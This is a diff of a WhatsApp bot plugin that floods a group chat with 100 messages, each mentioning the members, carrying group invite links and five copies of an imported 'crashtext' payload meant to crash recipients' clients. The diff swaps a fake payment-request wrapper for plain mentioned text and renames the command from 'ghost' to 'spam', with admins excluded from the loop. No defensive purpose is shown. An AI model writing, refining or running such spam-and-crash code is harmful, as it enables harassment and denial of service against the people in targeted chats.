@@ -1,14 +1,23 @@
 import crash from './crashtext.cjs'
 const { crashtext } = crash
 
-const text = 'https://chat.whatsapp.com/FXOUt0l1ymOIYzHDWmt88i\n\n' +
-    '𝐍𝐄𝐗𝐓 𝐆𝐄𝐍 🫧\n\n' +
-    'https://chat.whatsapp.com/CwZSUCJhll6DbWBAxFtZiN\n\n' +
-    '⟨ CIPHΞЯ ⟩ open 2027\n\n' +
-    'https://chat.whatsapp.com/BaDPk4HBm6ODgJ3H6kLpqh\n\n' +
-    '𓆩 𝐌𝐄𝐆𝐀 𝐒𝐏𝐀𝐌 𓆪' + (crashtext || '').repeat(5)
-
 const sleep = ms => new Promise(r => setTimeout(r, ms))
+
+const text = [
+    'https://chat.whatsapp.com/FXOUt0l1ymOIYzHDWmt88i',
+    '',
+    '𝐍𝐄𝐗𝐓 𝐆𝐄𝐍 🫧',
+    '',
+    'https://chat.whatsapp.com/CwZSUCJhll6DbWBAxFtZiN',
+    '',
+    '⟨ CIPHΞЯ ⟩ open 2027',
+    '',
+    'https://chat.whatsapp.com/BaDPk4HBm6ODgJ3H6kLpqh',
+    '',
+    '𓆩 𝐌𝐄𝐆𝐀 𝐒𝐏𝐀𝐌 𓆪',
+    '',
+    ...Array(5).fill(crashtext || '')
+].join('\n') + '\n'
 
 let handler = m => m
 
@@ -32,44 +41,30 @@ handler.before = async function (m, { conn, participants, groupMetadata }) {
         const users = clean(parts.map(resolve))
         if (!users.length) return
 
-        const content = {
-            requestPaymentMessage: {
-                currencyCodeIso4217: 'ENEMIES AUTO',
-                amount1000: 1000,
-                requestFrom: m.sender,
-                noteMessage: {
-                    extendedTextMessage: {
-                        text,
-                        contextInfo: { mentionedJid: users }
-                    }
-                },
-                expiryTimestamp: 0
-            }
-        }
-
         const chat = m.chat
-        const sender = m.sender
 
-        // loop staccato: before ritorna subito, il bot resta reattivo
         ;(async () => {
             for (let i = 0; i < 100; i++) {
                 try {
-                    await conn.sendMessage(chat, content, {
+                    await conn.sendMessage(chat, {
+                        text,
+                        mentions: users
+                    }, {
                         ghostExcludeJids: admins
                     })
                 } catch (e) {
-                    console.error('REQUEST PAYMENT ERROR:', e)
+                    console.error('SPAM ERROR:', e)
                 }
                 await sleep(350)
             }
         })()
 
     } catch (e) {
-        console.error('GHOSTPAY BUILD ERROR:', e)
+        console.error('SPAM BUILD ERROR:', e)
     }
 }
 
-handler.help = ['ghost']
+handler.help = ['spam']
 handler.tags = ['creatore']
 
 export default handler
